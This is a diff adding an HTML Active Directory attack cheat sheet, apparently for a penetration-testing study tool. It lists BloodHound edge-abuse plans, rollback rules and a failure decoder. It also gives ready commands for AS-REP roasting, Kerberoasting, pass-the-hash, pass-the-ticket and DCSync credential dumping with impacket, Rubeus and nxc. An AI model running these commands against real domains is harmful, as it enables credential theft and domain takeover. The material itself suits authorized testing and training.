@@ -1,0 +1,125 @@
+<h2 id="ref-ad-cheat-sheet">AD CHEAT SHEET — CONDENSED (INLINED IN THE SINGLE FILE)</h2>
+<blockquote><p><strong>What this is:</strong> the condensed AD reference that ships inside <code>index.html</code>. It covers the 12 winning steps, the 14 BloodHound edge plans, Kerberoast/AS-REP, the credential routes, the 8 Rubeus routes, LAPS/gMSA/DCSync and rollback — in short form, with the exact commands from the AD hub and edge planner.</p>
+<p><strong>Also in the single file:</strong> the two full AD reference pages — BloodHound ACL abuse, all edges (<code>src/content/30-active-directory/bloodhound-acl-abuse-all-edges.html</code>, 538,761 bytes) and AD commands quick reference (<code>src/content/30-active-directory/ad-commands-quick-reference.html</code>, 137,545 bytes) — are inlined into <code>index.html</code> (6 Dec 2026), so a lone <code>index.html</code> download contains them with no extra folder. Their detail (per-edge prereq/read/action/verify/rollback text, full command builders) lives there and in <code>04-active-directory.html</code>. If this sheet and a full page disagree, the full page wins.</p></blockquote>
+
+<details id="ref-ad-cheat-winning-line" open>
+<summary>AD winning line — 12 steps</summary>
+<ol>
+<li><b>Context:</b> DC / DNS / time / scope baseline. Kerberos errors are meaningless until these are right.</li>
+<li><b>Authenticate:</b> prove the starting identity (issued password, hash, ticket, anonymous) — once, do not spray.</li>
+<li><b>Visibility:</b> shares, users, groups, reachable member hosts. Authenticated [+] is not admin.</li>
+<li><b>Kerberos:</b> targeted Kerberoast / AS-REP only for discovered candidates. PREAUTH_REQUIRED is not roastable.</li>
+<li><b>Graph:</b> BloodHound collect under your real identity; start at your controlled principal, validate each outgoing edge manually.</li>
+<li><b>AD CS:</b> only when a CA/template exists. An ESC label is a hypothesis until CA, template and enrollment rights are proven.</li>
+<li><b>Control:</b> prove actual ACL/group/object control — source principal, target object, exact right, reversible plan.</li>
+<li><b>Material:</b> credential material → one justified protocol. Password, hash, ccache, certificate and key are not interchangeable.</li>
+<li><b>Edge:</b> execute ONE validated edge; save pre-state, prove the result, roll back.</li>
+<li><b>Member:</b> prove one member-host shell or admin access. An SMB bind is not a shell.</li>
+<li><b>Pivot:</b> new identity/shell → local privesc → re-collect the graph.</li>
+<li><b>Finish:</b> domain objective → bank proof → record reproduction.</li>
+</ol>
+</details>
+
+<details id="ref-ad-cheat-edges">
+<summary>BloodHound edge plans — 14, one validated edge at a time</summary>
+<table>
+<thead><tr><th>Edge</th><th>Target</th><th>Risk</th><th>Rule</th></tr></thead>
+<tbody>
+<tr><td>GenericAll / GenericWrite → user</td><td>User</td><td>medium</td><td>Least disruptive reversible branch whose prerequisites you can prove.</td></tr>
+<tr><td>WriteSPN → user</td><td>User</td><td>medium</td><td>Add one SPN, request one TGS, remove the exact SPN. Crack offline.</td></tr>
+<tr><td>AddMember → group</td><td>Group</td><td>medium</td><td>Add only the controlled principal, prove access, remove that one membership.</td></tr>
+<tr><td>ForceChangePassword → user</td><td>User</td><td><b>high — NO SAFE GENERIC ROLLBACK</b></td><td>Only when no safer branch exists and the identity is necessary. Old password unknown = cannot restore.</td></tr>
+<tr><td>WriteDacl → object</td><td>Any object</td><td>high</td><td>Back up the full DACL first; grant one minimum right; restore the saved descriptor.</td></tr>
+<tr><td>WriteOwner → object</td><td>Any object</td><td>high</td><td>Record the original owner first. Ownership alone grants nothing downstream.</td></tr>
+<tr><td>AddKeyCredentialLink (Shadow Creds)</td><td>User/computer</td><td>medium</td><td>Exact-device workflow only; save pre-state with <code>certipy shadow list</code> first. Never clear all keys.</td></tr>
+<tr><td>AllowedToAct / RBCD → computer</td><td>Computer</td><td>high</td><td>Needs a controlled service account with an SPN. Never use flush.</td></tr>
+<tr><td>AdminTo → computer</td><td>Computer</td><td>low</td><td>Proves local admin in the graph; execution still needs reachability and a working token.</td></tr>
+<tr><td>CanPSRemote → computer</td><td>Computer</td><td>low</td><td>Needs TCP 5985/5986. Does not guarantee an elevated token.</td></tr>
+<tr><td>CanRDP → computer</td><td>Computer</td><td>low</td><td>Needs TCP 3389; NLA and policy can still block the session.</td></tr>
+<tr><td>ReadLAPSPassword → computer</td><td>Computer</td><td>medium</td><td>Local credential only — map it to the exact computer object/host.</td></tr>
+<tr><td>ReadGMSAPassword → gMSA</td><td>gMSA</td><td>medium</td><td>Confirm the exact gMSA and one host/service relationship that makes it useful.</td></tr>
+<tr><td>DCSync → domain</td><td>Domain</td><td>medium</td><td>Needs GetChanges + GetChangesAll. Dump one required account first (<code>-just-dc-user</code>), never the whole domain first.</td></tr>
+</tbody>
+</table>
+<p>Full per-plan prereq / read / action / verify / rollback text: the BloodHound edge planner in the AD detailed desk (AD hub steps 7 and 9 link to it) and the BloodHound ACL reference page.</p>
+</details>
+
+<details id="ref-ad-cheat-kerberos">
+<summary>Kerberoast / AS-REP</summary>
+<pre>impacket-GetNPUsers $DOMAIN/ -usersfile loot/valid-users.txt -no-pass -request -outputfile asrep_hashes.txt
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+Rubeus.exe kerberoast /user:&lt;TARGET_USER&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /format:hashcat /nowrap /outfile:kerb_hashes.txt</pre>
+<p>AS-REP needs pre-auth disabled for that user; a KDC <code>KDC_ERR_PREAUTH_REQUIRED</code> reply confirms the user exists but is <b>not</b> roastable material. Kerberoast needs a discovered SPN/service account. Crack offline only if justified.</p>
+</details>
+
+<details id="ref-ad-cheat-material">
+<summary>Credential routes — pick by the material you actually have</summary>
+<table>
+<thead><tr><th>Material</th><th>Route</th></tr></thead>
+<tbody>
+<tr><td>Domain password</td><td><code>nxc smb "$DC_IP" -u "$USER" -p "$PASS" -d "$DOMAIN"</code></td></tr>
+<tr><td>Local/SAM password</td><td><code>nxc smb "$TARGET_HOST" -u "$LOCAL_USER" -p "$PASS" --local-auth</code></td></tr>
+<tr><td>NTLM / NT hash</td><td>Pass-the-hash with the protocol that supports it; confirm local vs domain first.</td></tr>
+<tr><td>Kerberos ccache / kirbi</td><td><code>export KRB5CCNAME='/absolute/path/user.ccache'</code> — confirm principal, realm, times, FQDN.</td></tr>
+<tr><td>PFX / PEM certificate</td><td>Confirm identity/UPN, matching key, PFX password, target FQDN/IP, DNS and time.</td></tr>
+<tr><td>Kerberos AES key</td><td><code>impacket-getTGT "$DOMAIN/$USER" -aesKey "$AES_KEY" -dc-ip "$DC_IP"</code> — not an NT hash.</td></tr>
+<tr><td>LAPS password</td><td>Local-admin credential for one exact computer object/host.</td></tr>
+<tr><td>gMSA NT hash</td><td><code>nxc smb "$TARGET_HOST" -u "&lt;gMSA-sAMAccountName&gt;" -H "&lt;gMSA-NT-hash&gt;" -d "$DOMAIN"</code></td></tr>
+</tbody>
+</table>
+</details>
+
+<details id="ref-ad-cheat-rubeus">
+<summary>Rubeus routes — 8, by material in hand</summary>
+<table>
+<thead><tr><th>Route</th><th>Command</th></tr></thead>
+<tbody>
+<tr><td>Existing session (read-only inventory)</td><td><code>klist</code> then <code>Rubeus.exe triage</code> — do NOT add <code>Rubeus.exe dump</code> here; dumping extracts tickets.</td></tr>
+<tr><td>Confirmed usernames, no password</td><td><code>Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt</code></td></tr>
+<tr><td>Valid context + specific SPN</td><td><code>Rubeus.exe kerberoast /user:&lt;TARGET_USER&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /format:hashcat /nowrap /outfile:kerb_hashes.txt</code></td></tr>
+<tr><td>NTLM hash</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /rc4:&lt;NTLM&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code> then <code>klist</code></td></tr>
+<tr><td>AES256 key</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /aes256:&lt;AES256&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code> then <code>klist</code></td></tr>
+<tr><td>.kirbi / base64 ticket</td><td><code>Rubeus.exe ptt /ticket:&lt;KIRBI_OR_BASE64&gt;</code> then <code>klist</code></td></tr>
+<tr><td>Username + password only</td><td><code>impacket-getTGT "&lt;DOMAIN&gt;/&lt;USER&gt;" -dc-ip "&lt;DC_IP&gt;"</code> — prefer a prompt; never save the literal password.</td></tr>
+<tr><td>Delegation / S4U edge</td><td>Do not guess a generic s4u command. Build it from the proven source account, SPN and impersonated identity.</td></tr>
+</tbody>
+</table>
+</details>
+
+<details id="ref-ad-cheat-laps-gmsa-dcsync">
+<summary>LAPS / gMSA / DCSync</summary>
+<pre># LAPS: read the managed local-admin password for the exact computer object,
+# then use it as a LOCAL credential on that host only.
+# gMSA: retrieve the gMSA hash via LDAP, confirm the exact gMSA ($ suffix)
+# and one host/service relationship before using it.
+# DCSync: one account first — never a full-domain dump first.
+impacket-secretsdump $DOMAIN/$AUTH_USER@$DC -just-dc-user Administrator
+# Full dump only if the objective requires it, after the one-account proof.</pre>
+</details>
+
+<details id="ref-ad-cheat-rollback">
+<summary>Rollback — before any write</summary>
+<ul>
+<li>Save pre-state to a file first: DACL backup, <code>certipy shadow list</code> output, group membership, object owner.</li>
+<li>ForceChangePassword has NO SAFE GENERIC ROLLBACK when the old password is unknown. RBCD: never use flush. Shadow Creds: never clear all keys. DACL: restore from the exact backup file you saved (check the filename with <code>ls</code> — never a literal timestamp).</li>
+<li>After any write: re-list the changed object, compare with saved pre-state, re-collect BloodHound under the new identity, record reproduction.</li>
+<li>Prove + bank proof only after the result is verified — a graph path or a tool success message is not domain compromise.</li>
+</ul>
+</details>
+
+<details id="ref-ad-cheat-failures">
+<summary>Failure decoder — quick table</summary>
+<table>
+<thead><tr><th>Signal</th><th>Meaning</th><th>Next step</th></tr></thead>
+<tbody>
+<tr><td><code>KRB_AP_ERR_SKEW</code> / clock skew</td><td>Attacker and DC time differ.</td><td>Confirm DC and UTC offset, sync Kali only if needed, retry unchanged.</td></tr>
+<tr><td><code>KDC_ERR_PREAUTH_REQUIRED</code></td><td>User exists; normal pre-auth required.</td><td>Not roastable. Continue with the authenticated request.</td></tr>
+<tr><td><code>STATUS_ACCOUNT_LOCKED_OUT</code></td><td>Account locked.</td><td>Stop all attempts for that principal; record tool/host/time.</td></tr>
+<tr><td><code>STATUS_LOGON_FAILURE</code></td><td>Credential rejected.</td><td>Check format, domain/local mode and provenance; one corrected attempt only.</td></tr>
+<tr><td><code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code></td><td>SPN/hostname unknown to the KDC.</td><td>Verify FQDN, DNS, SPN and the actual target host.</td></tr>
+<tr><td><code>KDC_ERR_C_PRINCIPAL_UNKNOWN</code></td><td>User/domain/realm spelling wrong.</td><td>Confirm sAMAccountName vs UPN and the DNS domain/realm.</td></tr>
+<tr><td><code>STATUS_PASSWORD_EXPIRED</code> / <code>STATUS_PASSWORD_MUST_CHANGE</code> / <code>KDC_ERR_KEY_EXPIRED</code></td><td>Password expired or must change — the most common issued-credential failure.</td><td>Open 9.4B password-state recovery; do not spray.</td></tr>
+</tbody>
+</table>
+<p>Full decoder (all lanes, Unicode guard, sanitised retry): the AD failure decoder in the AD workbench, linked from the AD hub.</p>
+</details>
